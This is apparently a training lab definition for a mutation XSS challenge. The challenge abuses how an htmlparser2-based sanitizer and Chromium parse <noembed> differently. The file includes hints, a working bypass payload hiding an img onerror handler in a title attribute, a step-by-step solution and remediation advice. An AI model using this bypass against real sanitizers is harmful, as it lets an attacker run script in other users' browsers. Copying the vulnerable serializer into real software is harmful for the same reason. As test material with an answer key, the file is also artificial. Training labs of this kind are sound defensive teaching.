@@ -1,0 +1,96 @@
+id: mxss-server-parser
+order: 24
+title: Mutation XSS from a server/browser HTML parser differential
+category: mutation
+difficulty: advanced
+summary: Project documents are cleaned by an htmlparser2-based sanitizer that parses <noembed> differently from browsers.
+description: |
+  Project **Docs** are cleaned on the server by an in-house sanitizer built on
+  htmlparser2. It removes dangerous elements, every `on…` attribute and script
+  URLs, then serialises the tree back to HTML. Typical payloads are neutralised.
+
+  Publish a document in **Brand Refresh 2026** that runs script when
+  **Priya Shah** opens it. Real Chromium is used to verify execution — the parser
+  behaviour is not simulated.
+application:
+  feature: Projects — documents
+  route: /projects/[projectId]/docs/[docId]
+  method: POST /projects/:code/docs (store) / GET /projects/:code/docs/:id (render)
+vulnerable_input:
+  source: Stored document HTML (project_docs.body_html)
+  name: body_html
+output_context: HTML element content, re-parsed by the browser's HTML parser (#doc-body)
+sink: sanitizeDocumentHtml() → legacySerialize() → <%- doc.body_html %>
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-436
+      name: Interpretation Conflict
+    - id: CWE-184
+      name: Incomplete List of Disallowed Inputs
+learning_objectives:
+  - Understand parser differentials between a server-side HTML library and the browser.
+  - Learn which elements browsers parse as raw text (style, script, xmp, iframe, noembed, noframes, noscript when scripting is enabled).
+  - See why sanitizers must parse exactly like the browser that will render the output.
+prerequisites:
+  - Completed "Rich-text editor with a misconfigured HTML sanitizer".
+  - Familiarity with the HTML tokenizer states (data, raw text, attribute value).
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens on /projects/P-1049/docs/<id> while Priya reads your document.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/projects/P-1049/docs/\d+$
+  victim_steps:
+    - login: victim
+    - goto: /projects/P-1049
+    - click: { selector: '#docs a.list-title', text: 'Launch checklist' }
+    - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or ./nexa-lab reset mxss-server-parser). New documents are removed.
+  control_api: 'POST /control/activate {"labId": "mxss-server-parser", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/lib/sanitizers.js
+    - services/app/src/routes/projects.js
+  region: lab:mxss-server-parser
+  vulnerable: htmlparser2 parses <noembed> children as markup; the serialiser leaves < and > unescaped in attribute values.
+  secure: sanitizeRichText() — allowlist sanitizer; <noembed> is dropped and attribute values are fully encoded.
+  secure_reference: services/app/src/lib/sanitizers.js (#region lab:mxss-server-parser)
+  data_flow:
+    - 'Source: POST /projects/P-1049/docs body_html'
+    - 'Transfer: parseDocument() (htmlparser2) → legacyClean() → legacySerialize()'
+    - 'Storage: project_docs.body_html'
+    - 'Sink: <div id="doc-body"><%- doc.body_html %></div> parsed by Chromium'
+    - 'Mutation: in the browser, <noembed> is raw text until the first </noembed> — which sits inside the attribute value'
+  root_cause: >-
+    The sanitizer's parser and the browser's parser disagree about where markup ends.
+    What the sanitizer saw as an attribute value, the browser sees as new elements.
+  remediation: >-
+    Use a maintained allowlist sanitizer that drops unknown/raw-text elements and encodes
+    attribute values, or sanitize in the browser with DOMPurify / the Sanitizer API,
+    which use the browser's own parser.
+hints:
+  - Event handlers on real elements are always removed. Can you hide one inside something the sanitizer considers harmless?
+  - Which elements does a browser treat as raw text? Does htmlparser2 agree for all of them?
+  - Put the closing tag of a raw-text element inside an attribute value.
+solution:
+  payload: '<p>Draft checklist</p><noembed><b title="</noembed><img src=x onerror=alert(document.domain)>">Notes</b></noembed>'
+  walkthrough: |
+    1. In **Brand Refresh 2026 → New document**, switch the editor to `</> HTML`.
+    2. htmlparser2 parses `<noembed><b title="…">` as a `<b>` element whose *title* contains `</noembed><img …>`. The title is harmless, so it survives.
+    3. The serialiser writes the title back without encoding `<` and `>`.
+    4. Chromium parses `<noembed>` as raw text, which ends at the first `</noembed>` — inside the title. The `<img onerror>` that follows becomes a real element.
+    5. Publish as **Launch checklist** and run the victim simulation.
+regression:
+  attacker_steps:
+    - login: attacker
+    - goto: /projects/P-1049/docs/new
+    - post:
+        path: /projects/P-1049/docs
+        form:
+          title: Launch checklist
+          body_html: '<p>Draft checklist</p><noembed><b title="</noembed><img src=x onerror=alert(document.domain)>">Notes</b></noembed>'
